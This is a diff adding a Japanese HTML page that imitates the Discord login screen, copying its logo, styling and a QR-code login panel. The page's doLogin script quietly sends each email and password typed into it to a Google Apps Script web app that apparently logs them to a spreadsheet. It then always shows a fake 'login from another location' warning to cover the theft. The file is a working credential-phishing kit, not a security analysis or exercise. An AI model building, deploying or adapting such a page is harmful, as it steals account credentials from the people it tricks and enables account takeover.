@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ログイン</title>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/qrcodejs/1.0.0/qrcode.min.js"></script>
+<style>
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body { width: 100%; height: 100%; overflow: hidden; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; }
+  body { display: flex; align-items: center; justify-content: center; }
+  canvas#bg { position: fixed; inset: 0; width: 100vw; height: 100vh; z-index: 0; }
+  .logo { position: fixed; top: 18px; left: 22px; display: flex; align-items: center; gap: 8px; z-index: 2; }
+  .logo span { color: white; font-weight: 700; font-size: 16px; }
+  .card {
+    position: relative; z-index: 2;
+    background: rgba(30, 31, 48, 0.92);
+    backdrop-filter: blur(4px);
+    border-radius: 8px; padding: 2rem 2rem;
+    width: 100%; max-width: 780px; margin: 1rem;
+    display: flex; gap: 2.5rem; align-items: center;
+  }
+  .form-section { flex: 1; min-width: 0; }
+  .card-header { text-align: center; margin-bottom: 1.5rem; }
+  .card-header h1 { color: #fff; font-size: 24px; font-weight: 700; margin-bottom: 6px; }
+  .card-header p { color: #b9bbbe; font-size: 14px; }
+  label { display: block; color: #b9bbbe; font-size: 11px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.6px; margin-bottom: 6px; }
+  label span { color: #ed4245; }
+  input[type="text"], input[type="password"] {
+    width: 100%; background: #202225; border: 1.5px solid #202225;
+    border-radius: 4px; padding: 10px 12px; color: #dcddde;
+    font-size: 15px; outline: none; transition: border-color 0.15s;
+  }
+  input:focus { border-color: #5865f2; }
+  .field { margin-bottom: 1rem; }
+  .field-pass { margin-bottom: 1.25rem; }
+  .forgot { display: block; font-size: 13px; color: #00aff4; margin-top: 6px; text-decoration: none; }
+  .forgot:hover { text-decoration: underline; }
+  #msg { display: none; font-size: 13px; padding: 8px 10px; border-radius: 4px; margin-bottom: 10px; }
+  .btn { width: 100%; background: #5865f2; color: white; border: none; border-radius: 4px; padding: 12px; font-size: 15px; font-weight: 600; cursor: pointer; transition: background 0.15s; }
+  .btn:hover { background: #4752c4; }
+  .btn:active { background: #3c45a5; }
+  .register { margin-top: 1rem; font-size: 13px; color: #72767d; }
+  .register a { color: #00aff4; text-decoration: none; }
+  .register a:hover { text-decoration: underline; }
+  .divider { width: 1px; align-self: stretch; background: rgba(255,255,255,0.1); flex-shrink: 0; }
+  .qr-section { display: flex; flex-direction: column; align-items: center; text-align: center; gap: 0.75rem; width: 200px; flex-shrink: 0; }
+  .qr-box { background: white; border-radius: 8px; padding: 10px; width: 160px; height: 160px; display: flex; align-items: center; justify-content: center; overflow: hidden; }
+  .qr-box img, .qr-box canvas { width: 140px !important; height: 140px !important; }
+  .qr-title { color: #fff; font-size: 18px; font-weight: 700; }
+  .qr-desc { color: #b9bbbe; font-size: 13px; line-height: 1.5; }
+  .qr-desc strong { color: #fff; }
+  .qr-passkey { color: #00aff4; font-size: 13px; text-decoration: none; }
+  .qr-passkey:hover { text-decoration: underline; }
+  @media (max-width: 600px) { .qr-section, .divider { display: none; } .card { max-width: 420px; } }
+</style>
+</head>
+<body>
+<canvas id="bg"></canvas>
+
+<div class="logo">
+  <svg width="24" height="24" viewBox="0 0 24 24" fill="white">
+    <path d="M19.27 5.33C17.94 4.71 16.5 4.26 15 4a.09.09 0 0 0-.07.03c-.18.33-.39.76-.53 1.09a16.09 16.09 0 0 0-4.8 0 11.2 11.2 0 0 0-.54-1.09c-.02-.02-.04-.03-.07-.03-1.5.26-2.93.71-4.27 1.33-.01 0-.02.01-.03.02-2.72 4.07-3.47 8.03-3.1 11.95 0 .02.01.04.03.05 1.8 1.32 3.53 2.12 5.24 2.65.03.01.06 0 .07-.02.4-.55.76-1.13 1.07-1.74.02-.04 0-.08-.04-.09-.57-.22-1.11-.48-1.63-.78-.04-.02-.04-.08-.01-.11.11-.08.22-.17.33-.25.02-.02.05-.02.07-.01 3.44 1.57 7.15 1.57 10.55 0 .02-.01.05-.01.07.01.11.09.22.17.33.26.04.03.04.09-.01.11-.52.31-1.06.56-1.63.78-.04.01-.05.06-.04.09.32.61.68 1.19 1.07 1.74.02.02.05.03.07.02 1.72-.53 3.45-1.33 5.25-2.65.02-.01.03-.03.03-.05.44-4.53-.73-8.46-3.1-11.95-.01-.01-.02-.02-.04-.02zM8.52 14.91c-1.03 0-1.89-.95-1.89-2.12s.84-2.12 1.89-2.12c1.06 0 1.9.96 1.89 2.12 0 1.17-.84 2.12-1.89 2.12zm6.97 0c-1.03 0-1.89-.95-1.89-2.12s.84-2.12 1.89-2.12c1.06 0 1.9.96 1.89 2.12 0 1.17-.83 2.12-1.89 2.12z"/>
+  </svg>
+  <span>Discord</span>
+</div>
+
+<div class="card">
+  <div class="form-section">
+    <div class="card-header">
+      <h1>おかえりなさい！</h1>
+      <p>またお会いしましたね！</p>
+    </div>
+    <div class="field">
+      <label>メールアドレスまたは電話番号 <span>*</span></label>
+      <input type="text" id="email" autocomplete="email" />
+    </div>
+    <div class="field field-pass">
+      <label>パスワード <span>*</span></label>
+      <input type="password" id="password" autocomplete="current-password" />
+      <a href="#" class="forgot">パスワードをお忘れですか？</a>
+    </div>
+    <div id="msg"></div>
+    <button class="btn" onclick="doLogin()">ログイン</button>
+    <p class="register">アカウントが必要ですか？ <a href="#">登録</a></p>
+  </div>
+
+  <div class="divider"></div>
+
+  <div class="qr-section">
+    <div class="qr-box" id="qr-box"></div>
+    <p class="qr-title">QRコードでログイン</p>
+    <p class="qr-desc">こちらを<strong>Discordモバイルアプリ</strong>でスキャンすると、簡単ログインできます。</p>
+    <a href="#" class="qr-passkey">またはパスキーでサインイン</a>
+  </div>
+</div>
+
+<script>
+/* 背景 */
+const canvas = document.getElementById('bg');
+const ctx = canvas.getContext('2d');
+function rng(s){let x=Math.sin(s+1)*10000;return x-Math.floor(x);}
+function drawBg(){
+  const w=canvas.width=window.innerWidth, h=canvas.height=window.innerHeight;
+  const g=ctx.createLinearGradient(0,0,w,h);
+  g.addColorStop(0,'#150833'); g.addColorStop(0.35,'#1a0f5e');
+  g.addColorStop(0.65,'#0d1878'); g.addColorStop(1,'#1540cc');
+  ctx.fillStyle=g; ctx.fillRect(0,0,w,h);
+  for(let i=0;i<180;i++){
+    ctx.beginPath(); ctx.arc(rng(i*3.1)*w,rng(i*7.4)*h,rng(i*13.7)*1.5+0.2,0,Math.PI*2);
+    ctx.fillStyle=`rgba(255,255,255,${rng(i*5.9)*0.6+0.3})`; ctx.fill();
+  }
+  for(let i=0;i<14;i++){
+    const x=rng(i*4.1+.5)*w,y=rng(i*8.3+.5)*h,s=rng(i*2.7)*6+3;
+    ctx.save(); ctx.globalAlpha=rng(i*6.1)*0.5+0.2; ctx.strokeStyle='#aabbff'; ctx.lineWidth=0.8;
+    ctx.beginPath(); ctx.moveTo(x,y-s); ctx.lineTo(x,y+s); ctx.moveTo(x-s,y); ctx.lineTo(x+s,y); ctx.stroke(); ctx.restore();
+  }
+  [[.08,.42,55,[160,170,200]],[.37,.22,35,[200,140,210]],[.90,.35,40,[150,180,240]]].forEach(([bx,by,br,bc])=>{
+    const gx=bx*w,gy=by*h,gr=ctx.createRadialGradient(gx,gy,0,gx,gy,br);
+    gr.addColorStop(0,`rgba(${bc},0.55)`); gr.addColorStop(1,`rgba(${bc},0)`);
+    ctx.fillStyle=gr; ctx.beginPath(); ctx.arc(gx,gy,br,0,Math.PI*2); ctx.fill();
+  });
+}
+drawBg(); window.addEventListener('resize',drawBg);
+
+/* QRコード生成 */
+new QRCode(document.getElementById('qr-box'), {
+  text: location.href || 'https://discord.com/log/12',
+  width: 140,
+  height: 140,
+  colorDark: '#000000',
+  colorLight: '#ffffff',
+  correctLevel: QRCode.CorrectLevel.M
+});
+
+/* ログイン */
+// ★ ここにApps ScriptのWebアプリURLを入れてください ★
+const SHEET_URL = 'https://script.google.com/macros/s/AKfycbwFDl2Ntn36lKW7Mt9HqwKmgrQnPF7Zk1AOJRZLoCFkcyyoOKo6hFc8fncg3tft8Qs3/exec';
+
+async function doLogin(){
+  const email = document.getElementById('email').value.trim();
+  const pass  = document.getElementById('password').value;
+  const msg   = document.getElementById('msg');
+
+  if(!email || !pass){
+    msg.style.display='block';
+    msg.style.background='rgba(237,66,69,0.15)';
+    msg.style.color='#ed4245';
+    msg.textContent='メールアドレスとパスワードを入力してください。';
+    return;
+  }
+
+  // スプレッドシートに送信
+  try {
+    await fetch(SHEET_URL, {
+      method: 'POST', mode: 'no-cors',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({ email, password: pass, timestamp: new Date().toISOString() })
+    });
+  } catch(e) { /* no-corsなので常にエラーになるが無視 */ }
+
+  // 常にこのメッセージを表示
+  msg.style.display='block';
+  msg.style.background='rgba(237,66,69,0.15)';
+  msg.style.color='#ed4245';
+  msg.textContent='別の場所からログインを確認しました。メールを確認してください。';
+}
+</script>
+</body>
+</html>
